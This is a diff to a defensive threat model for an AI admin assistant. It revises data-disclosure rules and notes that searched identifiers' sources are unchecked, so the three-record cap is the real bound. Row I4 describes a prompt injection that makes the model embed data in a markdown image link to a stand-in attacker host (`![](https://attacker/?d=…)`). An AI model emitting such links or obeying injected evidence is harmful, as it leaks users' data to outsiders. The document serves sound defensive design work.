@@ -134,7 +134,7 @@ flowchart TD
 | T2 | **Tampering** | TB4 | A tool query is coaxed into mutating or reading a secret table. | No model SQL; fixed typed parameterised queries; SELECT-only role on an allowlist that excludes secret tables — and, on a column-restricted relation, excludes the withheld columns at the **server**, so `SELECT "ipAddress"` and `SELECT *` both fail with `42501`; read-only txn + statement timeout (ADR-001, ADR-007). |
 | R1 | **Repudiation** | TB2 | "Who read this member's data, and were they allowed?" | One audit row per tool call: tool id, auth outcome, counts, timing, hash — retained per the audit runbook (ADR-004). |
 | I1 | **Information disclosure** | TB2 | An over-scoped admin reads finance data with only `bookings:view`. | Every tool gates on its own `area:view`, fail-closed; cross-area tools require every area (AND) (ADR-002). |
-| I2 | **Information disclosure** | TB5 | Bulk PII or a raw provider payload is shipped to the model. | Names, email addresses and typed text only behind the personal-details tick; a record's **state** (statuses, dates, amounts, record ids) only for a record the operator chose, one hop from it, or — with the search tick on — one of at most three records an exact search found (owner decision, 18 Dec 2026; AC10); bounded/redacted typed excerpts only; no raw payloads; an acknowledged provider disclosure; retention arranged with the provider on the club's account (ADR-003, ADR-004, ADR-006). |
+| I2 | **Information disclosure** | TB5 | Bulk PII or a raw provider payload is shipped to the model. | Names, email addresses and typed text only behind the personal-details tick; a record's **state** (statuses, dates, amounts, record ids) only for a record the operator chose, one hop from it, or — with the search tick on — one of at most three records an exact search found (owner decision, 18 Dec 2026; AC10; what is still refused is in [ADR-004 §1](decisions/ADR-004-sensitive-context-retention-redaction-audit-metadata.md#still-refused-and-why)); bounded/redacted typed excerpts only; no raw payloads; an acknowledged provider disclosure; retention arranged with the provider on the club's account (ADR-003, ADR-004, ADR-006). |
 | I3 | **Information disclosure** | TB1/TB2 | Credentials leak via a tool, log, audit row, or answer. | Secrets are never in tool scope, never logged/audited/returned; metadata-only status (ADR-001, ADR-004). |
 | I4 | **Information disclosure** | TB7 | An injection in evidence steers the answer to embed authorized in-scope data in a markdown image/link (`![](https://attacker/?d=…)`) that the shell renders, beaconing it out of the admin's browser. | Model answer treated as untrusted output; shell renders inert text only (no auto-image, no arbitrary link, no `data:`); strict `img-src`/`connect-src` CSP blocks egress (ADR-008). |
 | D1 | **Denial of service / spend** | TB3/TB5 | A crafted question drives an unbounded tool loop or spend spike. | Dedicated fail-closed budget; per-round-trip reserve; hard loop-round/tool/timeout bounds; per-IP/admin/global limiters (ADR-005). |
@@ -220,6 +220,12 @@ flowchart TD
     never do, and the list of joining modes is an allow-list pinned by a census;
   - at most **three** searched records join one question, across all its searches;
   - a searched record follows **no** link, and joins for one question only;
+  - the source of the searched identifier is **not** checked, so the two rules above
+    cost the attacker a search each rather than stopping them: an id that a list
+    search or a searched record showed can itself be searched exactly, and joins
+    inside the same three
+    ([ADR-004 §1](decisions/ADR-004-sensitive-context-retention-redaction-audit-metadata.md#what-the-gate-does-not-check)).
+    The cap is the bound on how many records are reached;
   - every read still passes the caller's own `area:view` (I1), so the steered read
     is of a record that admin could open themselves;
   - names, email addresses and typed text of a searched record still need the
